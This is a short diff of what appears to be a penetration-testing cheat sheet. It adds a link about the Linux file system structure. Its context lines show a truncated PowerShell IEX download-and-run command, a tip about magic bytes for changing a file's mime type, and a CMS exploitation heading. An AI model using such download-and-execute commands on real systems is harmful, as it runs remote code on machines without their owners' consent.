@@ -42,6 +42,7 @@ Full command to download and run file >> echo IEX(New-Object Net.WebClient).Down
 ## Linux MISC
 ```
 Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
+Linux file system explained https://www.thegeekstuff.com/2010/09/linux-file-system-structure/
 ```
 ## CMS Exploitation/Info 
 ```sh
